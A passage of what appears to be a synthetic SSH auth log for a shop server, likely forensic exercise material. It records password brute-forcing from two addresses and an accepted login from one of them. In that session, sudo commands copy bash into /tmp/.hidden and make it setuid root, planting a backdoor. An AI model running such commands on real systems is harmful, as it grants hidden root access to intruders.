password for test from 198.51.100.77 port 39281 ssh2\n2026-12-05T01:08:04.526647+07:00 shop-server sshd[4447]: Failed password for test from 198.51.100.77 port 48907 ssh2\n2026-12-05T01:08:15.461658+07:00 shop-server sshd[6743]: Failed password for root from 198.51.100.77 port 30423 ssh2\n2026-12-05T01:08:26.471892+07:00 shop-server sshd[1002]: Failed password for user from 198.51.100.77 port 33807 ssh2\n2026-12-05T01:08:37.282740+07:00 shop-server sshd[6801]: Failed password for user from 198.51.100.77 port 31891 ssh2\n2026-12-05T01:08:48.532527+07:00 shop-server sshd[9239]: Failed password for oracle from 198.51.100.77 port 51248 ssh2\n2026-12-05T01:08:59.952857+07:00 shop-server sshd[1568]: Failed password for oracle from 198.51.100.77 port 32483 ssh2\n2026-12-05T01:09:10.911778+07:00 shop-server sshd[5739]: Failed password for ubuntu from 198.51.100.77 port 38522 ssh2\n2026-12-05T01:09:21.595003+07:00 shop-server sshd[7345]: Failed password for git from 198.51.100.77 port 49826 ssh2\n2026-12-05T01:09:32.304145+07:00 shop-server sshd[9717]: Failed password for postgres from 198.51.100.77 port 52461 ssh2\n2026-12-05T01:09:43.519625+07:00 shop-server sshd[4608]: Failed password for user from 198.51.100.77 port 42780 ssh2\n2026-12-05T01:09:54.310731+07:00 shop-server sshd[5686]: Failed password for user from 198.51.100.77 port 46169 ssh2\n2026-12-05T01:10:05.425213+07:00 shop-server sshd[7723]: Failed password for root from 198.51.100.77 port 32741 ssh2\n2026-12-05T01:10:10.337011+07:00 shop-server CRON[6656]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T01:10:16.804858+07:00 shop-server sshd[5509]: Failed password for test from 198.51.100.77 port 38687 ssh2\n2026-12-05T01:10:27.511166+07:00 shop-server sshd[3876]: Failed password for test from 198.51.100.77 port 31706 ssh2\n2026-12-05T01:10:38.138803+07:00 shop-server sshd[8095]: Failed password for oracle from 198.51.100.77 port 33302 ssh2\n2026-12-05T01:10:49.603625+07:00 shop-server sshd[9478]: Failed password for admin from 198.51.100.77 port 31031 ssh2\n2026-12-05T01:11:00.701804+07:00 shop-server sshd[6682]: Failed password for postgres from 198.51.100.77 port 35711 ssh2\n2026-12-05T01:11:11.214657+07:00 shop-server sshd[2551]: Failed password for git from 198.51.100.77 port 38661 ssh2\n2026-12-05T01:11:22.530408+07:00 shop-server sshd[7011]: Failed password for postgres from 198.51.100.77 port 59591 ssh2\n2026-12-05T01:11:33.168641+07:00 shop-server sshd[1111]: Failed password for postgres from 198.51.100.77 port 40253 ssh2\n2026-12-05T01:11:44.486121+07:00 shop-server sshd[1893]: Failed password for test from 198.51.100.77 port 31617 ssh2\n2026-12-05T01:11:55.977135+07:00 shop-server sshd[5278]: Failed password for postgres from 198.51.100.77 port 43536 ssh2\n2026-12-05T01:12:06.865498+07:00 shop-server sshd[1483]: Failed password for admin from 198.51.100.77 port 46664 ssh2\n2026-12-05T01:12:17.467516+07:00 shop-server sshd[3232]: Failed password for ubuntu from 198.51.100.77 port 44158 ssh2\n2026-12-05T01:12:28.603270+07:00 shop-server sshd[2504]: Failed password for root from 198.51.100.77 port 41412 ssh2\n2026-12-05T01:12:39.317686+07:00 shop-server sshd[4901]: Failed password for test from 198.51.100.77 port 53185 ssh2\n2026-12-05T01:12:50.431296+07:00 shop-server sshd[3441]: Failed password for admin from 198.51.100.77 port 53969 ssh2\n2026-12-05T01:13:01.404606+07:00 shop-server sshd[3712]: Failed password for postgres from 198.51.100.77 port 56280 ssh2\n2026-12-05T01:13:12.394284+07:00 shop-server sshd[9935]: Failed password for root from 198.51.100.77 port 48564 ssh2\n2026-12-05T01:13:23.919865+07:00 shop-server sshd[1595]: Failed password for user from 198.51.100.77 port 47259 ssh2\n2026-12-05T01:13:34.508893+07:00 shop-server sshd[8784]: Failed password for git from 198.51.100.77 port 44399 ssh2\n2026-12-05T01:13:45.369624+07:00 shop-server sshd[7648]: Failed password for git from 198.51.100.77 port 39343 ssh2\n2026-12-05T01:13:56.864439+07:00 shop-server sshd[3550]: Failed password for test from 198.51.100.77 port 43203 ssh2\n2026-12-05T01:14:07.420594+07:00 shop-server sshd[3097]: Failed password for oracle from 198.51.100.77 port 59460 ssh2\n2026-12-05T01:14:18.790674+07:00 shop-server sshd[4049]: Failed password for admin from 198.51.100.77 port 34650 ssh2\n2026-12-05T01:14:29.979100+07:00 shop-server sshd[8742]: Failed password for root from 198.51.100.77 port 30806 ssh2\n2026-12-05T01:14:40.787711+07:00 shop-server sshd[8823]: Failed password for git from 198.51.100.77 port 39759 ssh2\n2026-12-05T01:14:51.201627+07:00 shop-server sshd[2785]: Failed password for git from 198.51.100.77 port 57718 ssh2\n2026-12-05T01:15:02.721242+07:00 shop-server sshd[8374]: Failed password for test from 198.51.100.77 port 58874 ssh2\n2026-12-05T01:15:13.723401+07:00 shop-server sshd[3982]: Failed password for git from 198.51.100.77 port 36004 ssh2\n2026-12-05T01:15:24.561470+07:00 shop-server sshd[3317]: Failed password for admin from 198.51.100.77 port 56348 ssh2\n2026-12-05T01:15:35.964644+07:00 shop-server sshd[3708]: Failed password for oracle from 198.51.100.77 port 46100 ssh2\n2026-12-05T01:15:46.365072+07:00 shop-server sshd[1771]: Failed password for postgres from 198.51.100.77 port 49369 ssh2\n2026-12-05T01:15:57.418485+07:00 shop-server sshd[5721]: Failed password for admin from 198.51.100.77 port 34752 ssh2\n2026-12-05T01:16:08.585630+07:00 shop-server sshd[2449]: Failed password for postgres from 198.51.100.77 port 42840 ssh2\n2026-12-05T01:16:19.283749+07:00 shop-server sshd[2143]: Failed password for git from 198.51.100.77 port 30565 ssh2\n2026-12-05T01:16:30.915526+07:00 shop-server sshd[1597]: Failed password for root from 198.51.100.77 port 47436 ssh2\n2026-12-05T01:16:41.855355+07:00 shop-server sshd[8970]: Failed password for admin from 198.51.100.77 port 46071 ssh2\n2026-12-05T01:16:52.978199+07:00 shop-server sshd[3811]: Failed password for admin from 198.51.100.77 port 30620 ssh2\n2026-12-05T01:17:03.738903+07:00 shop-server sshd[6129]: Failed password for test from 198.51.100.77 port 35375 ssh2\n2026-12-05T01:17:14.337991+07:00 shop-server sshd[4070]: Failed password for postgres from 198.51.100.77 port 53167 ssh2\n2026-12-05T01:17:25.206341+07:00 shop-server sshd[9165]: Failed password for git from 198.51.100.77 port 51357 ssh2\n2026-12-05T01:17:36.503232+07:00 shop-server sshd[6497]: Failed password for git from 198.51.100.77 port 51123 ssh2\n2026-12-05T01:17:47.792412+07:00 shop-server sshd[5192]: Failed password for root from 198.51.100.77 port 40548 ssh2\n2026-12-05T01:17:58.706697+07:00 shop-server sshd[5756]: Failed password for test from 198.51.100.77 port 42055 ssh2\n2026-12-05T01:18:09.842004+07:00 shop-server sshd[1532]: Failed password for ubuntu from 198.51.100.77 port 33579 ssh2\n2026-12-05T01:18:20.679486+07:00 shop-server sshd[6079]: Failed password for user from 198.51.100.77 port 34643 ssh2\n2026-12-05T01:18:31.878809+07:00 shop-server sshd[7232]: Failed password for test from 198.51.100.77 port 34231 ssh2\n2026-12-05T01:18:42.447065+07:00 shop-server sshd[7962]: Failed password for postgres from 198.51.100.77 port 34589 ssh2\n2026-12-05T01:18:53.211842+07:00 shop-server sshd[5790]: Failed password for test from 198.51.100.77 port 31877 ssh2\n2026-12-05T01:19:04.724061+07:00 shop-server sshd[2804]: Failed password for user from 198.51.100.77 port 33035 ssh2\n2026-12-05T01:19:15.703577+07:00 shop-server sshd[1805]: Failed password for git from 198.51.100.77 port 44612 ssh2\n2026-12-05T01:19:26.947653+07:00 shop-server sshd[5697]: Failed password for root from 198.51.100.77 port 51084 ssh2\n2026-12-05T01:19:37.376838+07:00 shop-server sshd[9747]: Failed password for postgres from 198.51.100.77 port 54492 ssh2\n2026-12-05T01:19:48.174959+07:00 shop-server sshd[4753]: Failed password for user from 198.51.100.77 port 38053 ssh2\n2026-12-05T01:19:59.621927+07:00 shop-server sshd[6566]: Failed password for git from 198.51.100.77 port 53423 ssh2\n2026-12-05T01:20:10.312945+07:00 shop-server sshd[7673]: Failed password for root from 198.51.100.77 port 33907 ssh2\n2026-12-05T01:20:13.459989+07:00 shop-server CRON[2765]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T01:20:21.312389+07:00 shop-server sshd[9746]: Failed password for root from 198.51.100.77 port 46503 ssh2\n2026-12-05T01:20:32.806249+07:00 shop-server sshd[2935]: Failed password for git from 198.51.100.77 port 58438 ssh2\n2026-12-05T01:20:43.452022+07:00 shop-server sshd[7475]: Failed password for test from 198.51.100.77 port 56807 ssh2\n2026-12-05T01:20:54.558909+07:00 shop-server sshd[9895]: Failed password for oracle from 198.51.100.77 port 47563 ssh2\n2026-12-05T01:21:05.922377+07:00 shop-server sshd[3164]: Failed password for ubuntu from 198.51.100.77 port 32130 ssh2\n2026-12-05T01:21:16.839376+07:00 shop-server sshd[9976]: Failed password for ubuntu from 198.51.100.77 port 43119 ssh2\n2026-12-05T01:21:27.613237+07:00 shop-server sshd[4769]: Failed password for postgres from 198.51.100.77 port 38505 ssh2\n2026-12-05T01:21:38.195607+07:00 shop-server sshd[1464]: Failed password for git from 198.51.100.77 port 43288 ssh2\n2026-12-05T01:21:49.491275+07:00 shop-server sshd[5138]: Failed password for test from 198.51.100.77 port 45416 ssh2\n2026-12-05T01:22:00.189879+07:00 shop-server sshd[2873]: Failed password for postgres from 198.51.100.77 port 56015 ssh2\n2026-12-05T01:22:11.697070+07:00 shop-server sshd[8306]: Failed password for user from 198.51.100.77 port 35921 ssh2\n2026-12-05T01:22:22.342837+07:00 shop-server sshd[5805]: Failed password for root from 198.51.100.77 port 40205 ssh2\n2026-12-05T01:22:33.844733+07:00 shop-server sshd[5046]: Failed password for postgres from 198.51.100.77 port 47189 ssh2\n2026-12-05T01:22:44.602742+07:00 shop-server sshd[1976]: Failed password for root from 198.51.100.77 port 33683 ssh2\n2026-12-05T01:22:55.310823+07:00 shop-server sshd[5054]: Failed password for postgres from 198.51.100.77 port 32032 ssh2\n2026-12-05T01:23:06.104585+07:00 shop-server sshd[6265]: Failed password for user from 198.51.100.77 port 43835 ssh2\n2026-12-05T01:23:17.409699+07:00 shop-server sshd[8128]: Failed password for git from 198.51.100.77 port 39113 ssh2\n2026-12-05T01:23:28.249444+07:00 shop-server sshd[1448]: Failed password for ubuntu from 198.51.100.77 port 33020 ssh2\n2026-12-05T01:23:39.118746+07:00 shop-server sshd[6856]: Failed password for ubuntu from 198.51.100.77 port 47203 ssh2\n2026-12-05T01:23:50.293911+07:00 shop-server sshd[5445]: Failed password for git from 198.51.100.77 port 43305 ssh2\n2026-12-05T01:24:01.560066+07:00 shop-server sshd[7633]: Failed password for user from 198.51.100.77 port 56010 ssh2\n2026-12-05T01:24:12.431942+07:00 shop-server sshd[7746]: Failed password for postgres from 198.51.100.77 port 38694 ssh2\n2026-12-05T01:24:23.142101+07:00 shop-server sshd[2127]: Failed password for postgres from 198.51.100.77 port 30069 ssh2\n2026-12-05T01:24:34.688989+07:00 shop-server sshd[4822]: Failed password for root from 198.51.100.77 port 59808 ssh2\n2026-12-05T01:24:45.275899+07:00 shop-server sshd[9627]: Failed password for ubuntu from 198.51.100.77 port 37965 ssh2\n2026-12-05T01:24:56.308679+07:00 shop-server sshd[9438]: Failed password for oracle from 198.51.100.77 port 36934 ssh2\n2026-12-05T01:25:07.868483+07:00 shop-server sshd[4383]: Failed password for root from 198.51.100.77 port 57794 ssh2\n2026-12-05T01:25:18.878417+07:00 shop-server sshd[8284]: Failed password for git from 198.51.100.77 port 50120 ssh2\n2026-12-05T01:25:29.402043+07:00 shop-server sshd[7095]: Failed password for admin from 198.51.100.77 port 40555 ssh2\n2026-12-05T01:30:19.600880+07:00 shop-server CRON[4305]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T01:40:06.291810+07:00 shop-server CRON[7288]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T01:50:03.443634+07:00 shop-server CRON[2295]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T01:56:32.655461+07:00 shop-server sshd[5041]: Invalid user guest from 203.0.113.201 port 40459\n2026-12-05T02:00:19.251086+07:00 shop-server CRON[3720]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T02:06:08.229677+07:00 shop-server sshd[6267]: Invalid user pi from 203.0.113.202 port 44071\n2026-12-05T02:10:00.555231+07:00 shop-server CRON[6898]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T02:13:48.841697+07:00 shop-server sshd[2153]: Invalid user tomcat from 203.0.113.202 port 47649\n2026-12-05T02:20:09.884054+07:00 shop-server CRON[8948]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T02:30:06.728847+07:00 shop-server CRON[1278]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T02:40:08.976337+07:00 shop-server CRON[4963]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T02:50:16.948597+07:00 shop-server CRON[5503]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T02:54:50.962096+07:00 shop-server sshd[3825]: Invalid user ftp from 203.0.113.201 port 30601\n2026-12-05T02:56:35.177478+07:00 shop-server sshd[5545]: Invalid user ftp from 203.0.113.201 port 42418\n2026-12-05T03:00:01.987920+07:00 shop-server CRON[8136]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T03:01:47.302485+07:00 shop-server sshd[7850]: Invalid user tomcat from 203.0.113.202 port 42807\n2026-12-05T03:02:18.711097+07:00 shop-server sshd[1675]: Failed password for root from 203.0.113.45 port 63255 ssh2\n2026-12-05T03:02:25.325127+07:00 shop-server sshd[1507]: Failed password for admin from 203.0.113.45 port 35632 ssh2\n2026-12-05T03:02:32.554710+07:00 shop-server sshd[4625]: Failed password for ubuntu from 203.0.113.45 port 34578 ssh2\n2026-12-05T03:02:39.352353+07:00 shop-server sshd[1943]: Failed password for test from 203.0.113.45 port 57821 ssh2\n2026-12-05T03:02:46.161981+07:00 shop-server sshd[7973]: Failed password for oracle from 203.0.113.45 port 38113 ssh2\n2026-12-05T03:02:46.334083+07:00 shop-server CRON[1900]: pam_unix(cron:session): session closed for user root\n2026-12-05T03:02:53.761259+07:00 shop-server sshd[6339]: Failed password for root from 203.0.113.45 port 34054 ssh2\n2026-12-05T03:03:00.705136+07:00 shop-server sshd[5996]: Failed password for root from 203.0.113.45 port 55996 ssh2\n2026-12-05T03:03:07.151998+07:00 shop-server sshd[3011]: Failed password for admin from 203.0.113.45 port 33052 ssh2\n2026-12-05T03:03:14.683705+07:00 shop-server sshd[8232]: Failed password for root from 203.0.113.45 port 38727 ssh2\n2026-12-05T03:03:21.403677+07:00 shop-server sshd[4633]: Failed password for admin from 203.0.113.45 port 39453 ssh2\n2026-12-05T03:03:28.666950+07:00 shop-server sshd[2164]: Failed password for ubuntu from 203.0.113.45 port 50216 ssh2\n2026-12-05T03:03:35.687472+07:00 shop-server sshd[7885]: Failed password for test from 203.0.113.45 port 41844 ssh2\n2026-12-05T03:03:42.208061+07:00 shop-server sshd[5964]: Failed password for oracle from 203.0.113.45 port 42312 ssh2\n2026-12-05T03:03:49.490487+07:00 shop-server sshd[1998]: Failed password for root from 203.0.113.45 port 34114 ssh2\n2026-12-05T03:03:49.691783+07:00 shop-server CRON[1900]: pam_unix(cron:session): session closed for user root\n2026-12-05T03:03:56.162496+07:00 shop-server sshd[6270]: Failed password for root from 203.0.113.45 port 43497 ssh2\n2026-12-05T03:04:03.620528+07:00 shop-server sshd[6773]: Failed password for admin from 203.0.113.45 port 64846 ssh2\n2026-12-05T03:04:10.548363+07:00 shop-server sshd[7567]: Failed password for root from 203.0.113.45 port 50587 ssh2\n2026-12-05T03:04:17.588218+07:00 shop-server sshd[5996]: Failed password for admin from 203.0.113.45 port 59699 ssh2\n2026-12-05T03:04:24.479146+07:00 shop-server sshd[3655]: Failed password for ubuntu from 203.0.113.45 port 46280 ssh2\n2026-12-05T03:04:31.932967+07:00 shop-server sshd[2672]: Failed password for test from 203.0.113.45 port 45997 ssh2\n2026-12-05T03:04:38.185831+07:00 shop-server sshd[5905]: Failed password for oracle from 203.0.113.45 port 49677 ssh2\n2026-12-05T03:04:45.650708+07:00 shop-server sshd[5255]: Failed password for root from 203.0.113.45 port 52510 ssh2\n2026-12-05T03:04:52.864878+07:00 shop-server sshd[4876]: Failed password for root from 203.0.113.45 port 48870 ssh2\n2026-12-05T03:04:52.738539+07:00 shop-server CRON[1900]: pam_unix(cron:session): session closed for user root\n2026-12-05T03:04:59.176756+07:00 shop-server sshd[2167]: Failed password for admin from 203.0.113.45 port 63550 ssh2\n2026-12-05T03:05:06.538433+07:00 shop-server sshd[2551]: Failed password for root from 203.0.113.45 port 52416 ssh2\n2026-12-05T03:05:13.259367+07:00 shop-server sshd[8845]: Failed password for admin from 203.0.113.45 port 62044 ssh2\n2026-12-05T03:05:20.542182+07:00 shop-server sshd[1521]: Failed password for ubuntu from 203.0.113.45 port 35086 ssh2\n2026-12-05T03:05:27.901710+07:00 shop-server sshd[5771]: Failed password for test from 203.0.113.45 port 50561 ssh2\n2026-12-05T03:05:34.456644+07:00 shop-server sshd[6895]: Failed password for oracle from 203.0.113.45 port 52949 ssh2\n2026-12-05T03:05:41.723241+07:00 shop-server sshd[5268]: Failed password for root from 203.0.113.45 port 59897 ssh2\n2026-12-05T03:05:48.172103+07:00 shop-server sshd[8081]: Failed password for root from 203.0.113.45 port 36133 ssh2\n2026-12-05T03:10:15.941567+07:00 shop-server CRON[2213]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T03:20:00.383051+07:00 shop-server sshd[5083]: Failed password for root from 198.51.100.7 port 34259 ssh2\n2026-12-05T03:20:12.824804+07:00 shop-server CRON[2074]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T03:21:13.163616+07:00 shop-server sshd[7189]: Failed password for root from 198.51.100.7 port 50290 ssh2\n2026-12-05T03:22:26.778563+07:00 shop-server sshd[5934]: Failed password for root from 198.51.100.7 port 59205 ssh2\n2026-12-05T03:23:39.398420+07:00 shop-server sshd[7070]: Failed password for root from 198.51.100.7 port 55283 ssh2\n2026-12-05T03:24:52.801133+07:00 shop-server sshd[4042]: Failed password for root from 198.51.100.7 port 31478 ssh2\n2026-12-05T03:25:05.584122+07:00 shop-server sshd[4111]: Failed password for root from 198.51.100.7 port 41013 ssh2\n2026-12-05T03:30:17.115449+07:00 shop-server CRON[5467]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T03:37:50.339362+07:00 shop-server sshd[7589]: Invalid user pi from 203.0.113.202 port 31329\n2026-12-05T03:40:00.174711+07:00 shop-server CRON[6656]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T03:41:17.740595+07:00 shop-server sshd[2159]: Accepted password for nong from 203.0.113.45 port 62354 ssh2\n2026-12-05T03:41:18.161818+07:00 shop-server systemd-logind[701]: New session 42 of user nong.\n2026-12-05T03:44:02.328807+07:00 shop-server sudo:     nong : TTY=pts/0 ; PWD=/home/nong ; USER=root ; COMMAND=/usr/bin/cp /bin/bash /tmp/.hidden/bash\n2026-12-05T03:44:40.905550+07:00 shop-server sudo:     nong : TTY=pts/0 ; PWD=/home/nong ; USER=root ; COMMAND=/bin/chmod u+s /tmp/.hidden/bash\n2026-12-05T03:47:09.401394+07:00 shop-server systemd-logind[701]: Session 42 logged out. Waiting for processes to exit.\n2026-12-05T03:50:09.254330+07:00 shop-server CRON[4488]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T04:00:06.609100+07:00 shop-server CRON[9002]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T04:10:15.631447+07:00 shop-server CRON[2008]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T04:12:45.974944+07:00 shop-server sshd[9854]: Invalid user pi from 203.0.113.201 port 44405\n2026-12-05T04:20:10.329426+07:00 shop-server CRON[1339]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T04:30:15.232721+07:00 shop-server CRON[7726]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T04:40:15.941945+07:00 shop-server CRON[1606]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T04:50:07.746449+07:00 shop-server CRON[5198]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T05:00:14.608058+07:00 shop-server CRON[7920]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T05:07:13.906393+07:00 shop-server sshd[8065]: Invalid user tomcat from 203.0.113.201 port 38558\n2026-12-05T05:10:12.859514+07:00 shop-server CRON[8200]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T05:12:08.632073+07:00 shop-server sshd[2302]: Invalid user pi from 203.0.113.202 port 33434\n2026-12-05T05:20:06.186553+07:00 shop-server CRON[9163]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T05:30:02.835760+07:00 shop-server CRON[5554]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T05:40:09.487475+07:00 shop-server CRON[7442]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T05:50:00.569435+07:00 shop-server CRON[9601]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T06:00:18.886293+07:00 shop-server CRON[5848]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T06:10:08.294181+07:00 shop-server CRON[6955]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T06:13:26.571441+07:00 shop-server sshd[1990]: Invalid user ftp from 203.0.113.201 port 57660\n2026-12-05T06:20:16.311243+07:00 shop-server CRON[4130]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T06:30:16.968243+07:00 shop-server CRON[5242]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T06:40:10.396644+07:00 shop-server CRON[4044]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T06:50:00.763089+07:00 shop-server CRON[3572]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T07:00:15.902077+07:00 shop-server CRON[4379]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T07:10:07.838692+07:00 shop-server CRON[7124]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T07:20:17.673516+07:00 shop-server CRON[5402]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T07:30:17.433306+07:00 shop-server CRON[6669]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T07:40:19.347989+07:00 shop-server CRON[9137]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T07:50:11.715593+07:00 shop-server CRON[1255]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T08:00:20.551111+07:00 shop-server CRON[3905]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T08:01:17.623193+07:00 shop-server sshd[9075]: Accepted publickey for nong from 192.168.1.29 port 50795 ssh2\n2026-12-05T08:10:11.510593+07:00 shop-server CRON[6087]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T08:20:08.867761+07:00 shop-server CRON[4179]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T08:29:46.532808+07:00 shop-server sshd[4612]: Accepted publickey for nong from 192.168.1.23 port 43468 ssh2\n2026-12-05T08:30:14.728382+07:00 shop-server CRON[2398]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T08:32:13.305207+07:00 shop-server sudo:     nong : TTY=pts/0 ; PWD=/home/nong ; USER=root ; COMMAND=/usr/bin/systemctl status nginx\n2026-12-05T08:40:16.305669+07:00 shop-server CRON[4533]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T08:44:56.476229+07:00 shop-server sudo:     nong : TTY=pts/0 ; PWD=/home/nong ; USER=root ; COMMAND=/usr/bin/tail /var/log/syslog\n2026-12-05T08:49:59.210800+07:00 shop-server sshd[3755]: Accepted publickey for nong from 192.168.1.26 port 36313 ssh2\n2026-12-05T08:50:04.904802+07:00 shop-server sshd[8428]: Invalid user tomcat from 203.0.113.202 port 45284\n2026-12-05T08:50:13.701893+07:00 shop-server CRON[9672]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T08:58:10.439563+07:00 shop-server sshd[8964]: Failed password for somchai from 192.168.1.20 port 39886 ssh2\n2026-12-05T08:58:31.514002+07:00 shop-server sshd[6532]: Failed password for somchai from 192.168.1.20 port 33164 ssh2\n2026-12-05T08:58:52.175954+07:00 shop-server sshd[7927]: Accepted password for somchai from 192.168.1.20 port 36168 ssh2\n2026-12-05T09:00:01.483452+07:00 shop-server CRON[2210]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T09:00:03.885237+07:00 shop-server CRON[6545]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T09:03:59.911622+07:00 shop-server sshd[5690]: Accepted publickey for somchai from 192.168.1.28 port 55700 ssh2\n2026-12-05T09:10:18.326782+07:00 shop-server CRON[8326]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T09:11:21.190668+07:00 shop-server sudo:     nong : TTY=pts/0 ; PWD=/home/nong ; USER=root ; COMMAND=/usr/bin/systemctl status nginx\n2026-12-05T09:12:02.444397+07:00 shop-server sshd[8919]: Failed password for somchai from 192.168.1.25 port 43506 ssh2\n2026-12-05T09:14:53.711241+07:00 shop-server sshd[3814]: Accepted publickey for nong from 192.168.1.27 port 55602 ssh2\n2026-12-05T09:19:19.862350+07:00 shop-server sshd[6323]: Accepted publickey for nong from 192.168.1.35 port 59588 ssh2\n2026-12-05T09:20:08.247377+07:00 shop-server CRON[7039]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T09:28:46.522889+07:00 shop-server sshd[8738]: Failed password for somchai from 192.168.1.23 port 44656 ssh2\n2026-12-05T09:30:07.460279+07:00 shop-server CRON[6228]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T09:30:10.186486+07:00 shop-server sshd[5589]: Failed password for somchai from 192.168.1.30 port 41810 ssh2\n2026-12-05T09:31:51.395080+07:00 shop-server sudo:     somchai : TTY=pts/0 ; PWD=/home/somchai ; USER=root ; COMMAND=/usr/bin/apt update\n2026-12-05T09:34:16.406484+07:00 shop-server sudo:     nong : TTY=pts/0 ; PWD=/home/nong ; USER=root ; COMMAND=/usr/bin/apt update\n2026-12-05T09:38:15.847815+07:00 shop-server sshd[8861]: Failed password for somchai from 192.168.1.22 port 34248 ssh2\n2026-12-05T09:40:12.428366+07:00 shop-server CRON[1120]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T09:44:57.786120+07:00 shop-server sshd[9966]: Accepted publickey for somchai from 192.168.1.33 port 53626 ssh2\n2026-12-05T09:46:01.627827+07:00 shop-server sshd[6585]: Failed password for nong from 192.168.1.24 port 54102 ssh2\n2026-12-05T09:49:59.560376+07:00 shop-server sudo:     nong : TTY=pts/0 ; PWD=/home/nong ; USER=root ; COMMAND=/usr/bin/apt update\n2026-12-05T09:50:12.961406+07:00 shop-server CRON[3863]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T10:00:09.737949+07:00 shop-server CRON[1851]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T10:10:20.351448+07:00 shop-server CRON[9591]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T10:15:26.641510+07:00 shop-server sshd[6035]: Accepted publickey for nong from 192.168.1.23 port 32648 ssh2\n2026-12-05T10:20:10.139367+07:00 shop-server CRON[6463]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T10:20:51.135550+07:00 shop-server sudo:     somchai : TTY=pts/0 ; PWD=/home/somchai ; USER=root ; COMMAND=/usr/bin/apt update\n2026-12-05T10:30:20.448864+07:00 shop-server CRON[6537]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T10:40:16.809947+07:00 shop-server CRON[3842]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T10:50:15.346844+07:00 shop-server CRON[6062]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T11:00:18.898990+07:00 shop-server CRON[7920]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T11:04:23.238759+07:00 shop-server sudo:     nong : TTY=pts/0 ; PWD=/home/nong ; USER=root ; COMMAND=/usr/bin/systemctl status nginx\n2026-12-05T11:09:25.261834+07:00 shop-server sshd[9689]: Accepted publickey for nong from 192.168.1.22 port 58136 ssh2\n2026-12-05T11:10:01.476612+07:00 shop-server CRON[3092]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T11:11:59.861613+07:00 shop-server sshd[7872]: Accepted publickey for somchai from 192.168.1.21 port 51505 ssh2\n2026-12-05T11:20:11.461840+07:00 shop-server CRON[9696]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T11:30:12.796685+07:00 shop-server CRON[4384]: 